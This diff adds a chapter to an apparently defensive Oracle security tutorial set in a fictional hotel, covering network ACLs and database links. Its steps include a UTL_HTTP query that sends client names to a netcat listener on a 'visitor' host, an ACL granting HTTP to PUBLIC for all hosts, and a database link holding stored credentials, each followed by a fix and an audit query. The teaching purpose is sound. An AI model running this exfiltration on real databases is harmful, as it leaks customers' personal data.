@@ -18,6 +18,16 @@ const APPLI_WALLET = '/opt/reservations/coffre';
 const connectedTo = (logon: string, statements: string): string => `sqlplus -L -s '${logon}'@srv-ora/ORCL <<'FIN'\n${statements}\nFIN`;
 const ODILE_READS_A_CARD = connectedTo('odile/"trois sapins dans la brume"', 'SELECT nom, carte FROM hotel.clients\nWHERE client_id = 1;');
 const SERVICES_OF_MY_SESSION = connectedTo('system/Refuge-Altitude-2450', "SET PAGESIZE 0 LINESIZE 100\nSELECT network_service_banner FROM v$session_connect_info\nWHERE sid = SYS_CONTEXT('USERENV', 'SID');");
+const KARIM = 'CONNECT karim/"Neige-Bleue-26"';
+const HOST_ACES = 'SET LINESIZE 100\nCOLUMN host FORMAT a14\nCOLUMN privilege FORMAT a10\nCOLUMN principal FORMAT a18\nSELECT host, lower_port, privilege, principal, grant_type\nFROM dba_host_aces ORDER BY 1, 4;';
+const DATABASE_LINKS = 'SET LINESIZE 100\nCOLUMN owner FORMAT a8\nCOLUMN db_link FORMAT a12\nCOLUMN username FORMAT a10\nCOLUMN host FORMAT a18\nSELECT owner, db_link, username, host FROM dba_db_links;';
+const hostAce = (verb: 'APPEND' | 'REMOVE', host: string, principal: string, port?: number): string => [
+  'BEGIN', `  DBMS_NETWORK_ACL_ADMIN.${verb}_HOST_ACE(`, `    host => '${host}',`,
+  ...(port === undefined ? [] : [`    lower_port => ${port},`, `    upper_port => ${port},`]),
+  "    ace  => xs$ace_type(privilege_list => xs$name_list('http'),", `                        principal_name => '${principal}',`,
+  `                        principal_type => xs_acl.ptype_db)${verb === 'REMOVE' ? ',\n    remove_empty_acl => TRUE' : ''});`, 'END;', '/',
+].join('\n');
+const WEATHER_PAGE = "systemctl start nginx\necho 'Soleil, -4 degres, neige fraiche' > /var/www/html/meteo.txt\ncurl -s http://srv-appli/meteo.txt";
 
 export const PART_SIX_STEPS: readonly TutorialStep[] = [
 
@@ -82,4 +92,26 @@ export const PART_SIX_STEPS: readonly TutorialStep[] = [
   root('ch38-exo-ecran', APPLI, `${APPLICATION_SCRIPT} | grep Lefort`, [/^Marc Lefort\s+101/m]),
   root('ch38-exo-preuve', ORA, 'kill %1; wait\nls -l /tmp/ecran.pcap\nstrings /tmp/ecran.pcap | grep -c Lefort', [/ecran\.pcap$/m, /^0$/m]),
   root('ch38-exo-nettoyer', ORA, "shred -u /tmp/couloir.pcap\nrm /tmp/couloir2.pcap /tmp/ecran.pcap\ngrep -rl '4970-1012-3456-7890' /home /tmp /u01 2>/dev/null || echo 'Plus aucune trace'", [/^Plus aucune trace$/m]),
+
+  sql('ch39-paquets', "COLUMN table_name FORMAT a12\nCOLUMN grantee FORMAT a10\nSELECT table_name, grantee, privilege FROM dba_tab_privs\nWHERE table_name IN ('UTL_HTTP', 'UTL_SMTP', 'UTL_TCP', 'UTL_INADDR')\nAND grantee = 'PUBLIC' ORDER BY 1;", [/^UTL_HTTP\s+PUBLIC\s+EXECUTE$/m, /^UTL_TCP\s+PUBLIC\s+EXECUTE$/m]),
+  sql('ch39-karim', `${KARIM}\nSELECT utl_http.request('http://${HOSTS.visitor.address}:8080/') FROM dual;`, [/^ORA-29273: HTTP request failed$/m, /^ORA-24247: network access denied by access control list \(ACL\)$/m]),
+  sql('ch39-aces', HOST_ACES, [/^\*\s+RESOLVE\s+GSMADMIN_INTERNAL/m, /^localhost\s+RESOLVE\s+ORACLE_OCM/m], { forbids: [/PUBLIC/] }),
+  root('ch39-meteo', APPLI, WEATHER_PAGE, [/^Soleil, -4 degres, neige fraiche$/m]),
+  sql('ch39-bruno', hostAce('APPEND', '*', 'PUBLIC'), [/^PL\/SQL procedure successfully completed\.$/m]),
+  sql('ch39-meteo-lue', `${KARIM}\nSELECT utl_http.request('http://srv-appli/meteo.txt') AS meteo FROM dual;`, [/^Soleil, -4 degres, neige fraiche$/m]),
+  visitor('ch39-visiteur-ecoute', 'nc -l -p 8080 > butin.txt &', [/^\[1\] \d+$/m]),
+  sql('ch39-vol', `${KARIM}\nSELECT utl_http.request('http://${HOSTS.visitor.address}:8080/?' || LISTAGG(REPLACE(nom, ' ', '+'), ',')) AS r\nFROM hotel.clients_reception;`, [/ORA-29273|^R$/m], { forbids: [/ORA-24247/] }),
+  visitor('ch39-butin', 'head -n 1 butin.txt', [/^GET \/\?.*Anne\+Dupin.* HTTP\/1\.1/m]),
+  sql('ch39-enquete', HOST_ACES, [/^\*\s+HTTP\s+PUBLIC/m]),
+  sql('ch39-fermer', hostAce('REMOVE', '*', 'PUBLIC'), [/^PL\/SQL procedure successfully completed\.$/m]),
+  sql('ch39-revol', `${KARIM}\nSELECT utl_http.request('http://${HOSTS.visitor.address}:8080/') FROM dual;`, [/^ORA-24247/m]),
+  sql('ch39-juste', `${hostAce('APPEND', 'srv-appli', 'HOTEL', 80)}\nCREATE FUNCTION hotel.meteo RETURN VARCHAR2 IS\nBEGIN\n  RETURN utl_http.request('http://srv-appli/meteo.txt');\nEND;\n/\nGRANT EXECUTE ON hotel.meteo TO reception;`, [/^Function created\.$/m, /^Grant succeeded\.$/m]),
+  sql('ch39-juste-test', `${KARIM}\nSELECT hotel.meteo FROM dual;\nSELECT utl_http.request('http://srv-appli/meteo.txt') FROM dual;`, [/^Soleil, -4 degres, neige fraiche$/m, /^ORA-24247/m]),
+  sql('ch39-lien', "CREATE PUBLIC DATABASE LINK direction\n  CONNECT TO odile IDENTIFIED BY \"trois sapins dans la brume\"\n  USING 'srv-ora:1521/ORCL';", [/^Database link created\.$/m]),
+  sql('ch39-lien-karim', `${KARIM}\nSELECT nom, carte FROM hotel.clients_reception WHERE client_id = 1;\nSELECT nom, carte FROM hotel.clients@direction WHERE client_id = 1;`, [/^Anne Dupin\s+4970-1012-3456-7890$/m]),
+  sql('ch39-liens', DATABASE_LINKS, [/^PUBLIC\s+DIRECTION\s+ODILE/m]),
+  sql('ch39-lien-supprimer', 'DROP PUBLIC DATABASE LINK direction;', [/^Database link dropped\.$/m]),
+  sql('ch39-lien-droits', "COLUMN grantee FORMAT a24\nCOLUMN privilege FORMAT a30\nSELECT grantee, privilege FROM dba_sys_privs\nWHERE privilege LIKE 'CREATE%DATABASE LINK' ORDER BY 2, 1;", [/^DBA\s+CREATE PUBLIC DATABASE LINK$/m], { forbids: [/^(KARIM|LUCIE|HOTEL|APPLI)\s/m] }),
+  sql('ch39-exo-lucie', `GRANT EXECUTE ON hotel.meteo TO comptabilite;\nCONNECT lucie/"Renne-Rouge-26"\nSELECT hotel.meteo FROM dual;\nSELECT COUNT(*) FROM user_host_aces;`, [/^Soleil, -4 degres, neige fraiche$/m, /^\s+0$/m]),
+  sql('ch39-exo-surveillance', `CONNECT / as sysdba\nCOLUMN qui FORMAT a14\nCOLUMN ou FORMAT a24\nCOLUMN quoi FORMAT a10\nSELECT principal AS qui, host || ':' || lower_port AS ou, privilege AS quoi\nFROM dba_host_aces\nWHERE principal NOT IN (SELECT username FROM dba_users WHERE oracle_maintained = 'Y')\nUNION ALL\nSELECT owner, db_link, 'LIEN' FROM dba_db_links WHERE username IS NOT NULL;`, [/^HOTEL\s+srv-appli:80\s+HTTP$/m], { forbids: [/PUBLIC|LIEN/] }),
 ];
